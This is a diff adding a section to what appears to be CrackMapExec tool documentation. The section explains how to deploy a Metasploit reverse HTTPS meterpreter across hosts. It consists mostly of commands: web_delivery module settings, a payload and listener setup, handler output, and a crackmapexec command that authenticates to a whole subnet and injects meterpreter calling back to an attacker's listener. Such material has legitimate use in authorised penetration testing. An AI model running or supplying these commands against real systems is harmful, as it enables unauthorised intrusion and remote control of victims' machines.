@@ -55,6 +55,59 @@ password=abc123
 ```
 
 # Meterpreter
+
+We can use the ```metinject``` module launch a meterpreter using [Invoke-MetasploitPayload](https://github.com/jaredhaight/Invoke-MetasploitPayload) ```Invoke-MetasploitPayload.ps1``` script.
+
+On your Metasploit instance, run the following commands
+
+```
+use exploit/multi/script/web_delivery
+```
+The SRVHOST and SRVPORT variables are used for running the webserver to host the script
+```
+set SRVHOST 10.211.55
+set SRVPORT 8443
+set SSL true
+```
+The `target` variable determines what type of script we're using. `2` is for PowerShell
+```
+set target 2
+```
+
+Pick your payload. In this case, we'll use a reverse https meterpreter payload
+```
+set payload windows/meterpreter/reverse_https
+set LHOST 10.211.55
+set LPORT 443
+```
+
+Run the exploit
+```
+run -j
+```
+
+Once run, the web_delivery module will spin up the webserver to host the script and reverse listener for our meterpreter session.
+
+```
+msf exploit(web_delivery) > run -j
+[*] Exploit running as background job.
+
+[*] Started HTTPS reverse handler on https://10.211.55.4:8443/
+[*] Using URL: http://10.211.55.4:8080/eYEssEwv2D
+[*] Local IP: http://10.211.55.4:8080/eYEssEwv2D
+[*] Server started.
+```
+
+- Then just run the ```met_inject``` module and specify the LHOST and LPORT values:
+```
+#~ crackmapexec 192.168.10.0/24 -u username -p password -M metinject -o LHOST=192.168.10.3 LPORT=8443 RAND=eYEssEwv2D
+```
+
+===
+
+### Old way (not working anymore)
+===
+
 We can use the ```metinject``` module to directly inject meterpreter into memory using [PowerSploit's](https://github.com/PowerShellMafia/PowerSploit) ```Invoke-Shellcode.ps1``` script.
 
 - First setup your handler:
